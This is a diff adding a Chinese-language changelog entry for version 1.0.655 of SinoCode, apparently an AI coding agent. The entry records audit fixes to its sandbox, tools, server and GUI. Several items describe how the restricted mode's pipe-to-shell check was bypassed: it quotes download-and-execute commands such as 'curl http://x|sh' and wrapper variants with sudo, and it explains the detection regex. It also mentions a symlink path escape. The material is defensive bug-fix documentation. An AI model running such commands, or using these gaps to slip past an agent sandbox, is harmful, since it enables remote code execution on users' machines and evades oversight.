@@ -1,3 +1,54 @@
+## [1.0.655] — 2026-12-14
+
+### 审查修复：11 组确认缺陷落地，各配回归测试（详见 docs/bug-audit-2026-12-14.md）
+
+**安全与一致性**
+- **受限模式管道 RCE 漏拦（C1）**：`sinocode-sandbox` `has_pipe_to_shell` 由「按空白
+  拆 token 找独立 `|`、shell 紧贴管道」改为**按 `|` 字节位置扫描**（排除 `||`），
+  左段查下载词、右段跳过 `sudo/doas/env/nohup/command/exec/setsid/nice/time` 等
+  包装词后要求首个真实词为 shell。此前 `curl http://x|sh`（无空格）、
+  `curl u | sudo bash`（包装词）两类灾难命令整条漏拦。**全权模式整体放行属设计，
+  本判定只在受限模式生效。**
+- **tools 层同步（C1'）**：`sinocode-tools` `DANGER_RE` 的 `| (sh|bash)` 与
+  `curl/wget | sh` 分支加可选包装词前缀组，与沙箱侧同口径。
+- **server 沙箱装配口径分裂（A1）**：`sinocode-server` 启动与热重载补
+  `approval_policy` 与 `allowed_paths`（项目根），对齐 CLI/GUI
+  `build_sandbox_guard`。
+- **GUI 写路径符号链接逃逸（fs-2）**：`validate_path_within_root` 新增
+  `guard_write_target`，目标已存在时其真实路径也须在项目根内（此前只
+  canonicalize 父目录，根内指向根外的链接可越界写）。
+- **目录复制进自身/子目录无限递归（fs-1）**：`copy_entry` 复制目录前拒绝 `dest`
+  位于 `src` 之内（前端只拦全等）。
+
+**正确性与健壮性**
+- **延迟工具注册/装载竞态（C3/C4）**：`ToolRegistry::register_deferred` /
+  `take_deferred` 改为**单锁窗口**完成查重+插入 / 查重+摘除+登记，消除无锁窗口
+  下的静默覆盖与分类索引重复登记。
+- **server 原子写临时文件名固定（A7）**：`write_file` / `edit_file` 的临时名改为
+  pid+纳秒+进程内序号，避免并发写同一文件共用 `.tmp` 互相覆盖/rename 失败。
+- **GUI 运行态误判（GUI#5）**：`switch_session` / `delete_session` 改用
+  `agent_handle.inner().is_finished()` 判定，自然完成后句柄残留不再长期误判为
+  「运行中」。
+- **CLI 缓存键漏维度（cli-A）**：`ChatCacheKey` 补 `local_commands` 摘要，`!!`
+  结果变化会触发对话行重建，不再画旧输出。
+- **CLI raw mode 不回滚（cli-B）**：`TerminalGuard::init` 的 `execute!` 失败时主动
+  `disable_raw_mode()`，避免退出后终端留在 raw mode。
+- **GUI 监听残留（GUI#9）**：StatusBar 斜杠命令监听在 await 后立即注销，卸载
+  落在 await 期间时不再累积 Tauri 监听器。
+- **GUI 压缩提示残留（GUI#3）**：`finalizeFinishedTurn` 入口兜底清除
+  「正在压缩上下文...」临时行。
+
+**回归测试**：新增 `pipe_to_shell_*`（3）、`register_deferred_*` / `take_deferred_*`
+（2）、`unique_temp_path_*`（1）用例。
+
+**验证**：`cargo clippy -p sinocode-{sandbox,tools,server,cli} --all-targets -D warnings`
+通过；`check-wiring.ps1` 177 条 0 失败、零引用 28=28；前端 `npm run typecheck` +
+`npm run test`（832 通过）通过。
+
+**README 重写**：新增「Why SinoCode / 为什么选择 SinoCode」数据区块（本机实测
+CLI 单二进制 30.5 MiB、GUI 44.6 MiB、Rust 源码约 41.1 万行、5,636 个 `#[test]`
++ 832 前端用例）。
+
 ## [1.0.654] — 2026-12-13
 
 ### 审查：近 3 次修复复核无功能问题；思考提示轮换缩短到 3.5 秒
